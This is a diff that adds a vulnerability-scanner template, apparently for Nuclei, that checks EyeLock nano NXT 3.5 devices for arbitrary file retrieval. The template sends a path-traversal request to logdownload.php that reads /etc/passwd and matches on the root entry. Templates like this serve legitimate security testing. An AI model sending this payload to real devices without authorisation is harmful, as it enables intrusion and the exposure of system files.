@@ -1,0 +1,23 @@
+id: eyelock-nano-lfd
+info:
+  name: EyeLock nano NXT 3.5 - Arbitrary File Retrieval
+  severity: high
+  tags:
+  - iot
+  - lfi
+  - eyelock
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/scripts/logdownload.php?dlfilename=juicyinfo.txt&path=../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:[x*]:0:0:'
